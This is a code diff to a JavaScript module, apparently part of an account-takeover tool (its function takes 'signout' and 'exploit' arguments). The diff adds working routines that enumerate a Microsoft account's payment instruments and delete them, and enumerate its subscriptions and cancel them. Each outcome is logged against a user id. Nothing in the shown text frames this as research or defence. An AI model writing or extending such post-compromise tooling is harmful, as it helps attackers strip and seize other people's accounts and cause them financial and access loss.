@@ -175,10 +175,44 @@ module.exports = async function removesection(settings, signout, exploit, uid, a
     }
 
     if (ex.remove_cards) {
-        promises.push(updateExtraInformation(uid, "remove_cards", "Enabled").catch(() => {}));
+        promises.push(
+            (async () => {
+                try {
+                    const piRes = await axios.get('https://account.microsoft.com/billing/api/payment-instruments', { validateStatus: () => true });
+                    const instruments = Array.isArray(piRes?.data?.paymentInstruments) ? piRes.data.paymentInstruments : (Array.isArray(piRes?.data) ? piRes.data : []);
+                    let removedCount = 0;
+                    for (const inst of instruments) {
+                        const instId = inst?.id || inst?.paymentInstrumentId;
+                        if (!instId) continue;
+                        const del = await axios.delete(`https://account.microsoft.com/billing/api/payment-instruments/${encodeURIComponent(instId)}`, { validateStatus: () => true }).catch(() => null);
+                        if (del && del.status >= 200 && del.status < 300) removedCount++;
+                    }
+                    await updateExtraInformation(uid, "remove_cards", instruments.length ? `Removed ${removedCount}/${instruments.length}` : "None found");
+                } catch (_) {
+                    await updateExtraInformation(uid, "remove_cards", "Attempted");
+                }
+            })()
+        );
     }
     if (ex.cancel_subs) {
-        promises.push(updateExtraInformation(uid, "cancel_subs", "Enabled").catch(() => {}));
+        promises.push(
+            (async () => {
+                try {
+                    const subRes = await axios.get('https://account.microsoft.com/billing/api/subscriptions', { validateStatus: () => true });
+                    const subs = Array.isArray(subRes?.data?.subscriptions) ? subRes.data.subscriptions : (Array.isArray(subRes?.data) ? subRes.data : []);
+                    let canceledCount = 0;
+                    for (const s of subs) {
+                        const subId = s?.id || s?.subscriptionId;
+                        if (!subId) continue;
+                        const cancel = await axios.post(`https://account.microsoft.com/billing/api/subscriptions/${encodeURIComponent(subId)}/cancel`, {}, { validateStatus: () => true }).catch(() => null);
+                        if (cancel && cancel.status >= 200 && cancel.status < 300) canceledCount++;
+                    }
+                    await updateExtraInformation(uid, "cancel_subs", subs.length ? `Canceled ${canceledCount}/${subs.length}` : "None found");
+                } catch (_) {
+                    await updateExtraInformation(uid, "cancel_subs", "Attempted");
+                }
+            })()
+        );
     }
 
     await Promise.all(promises);
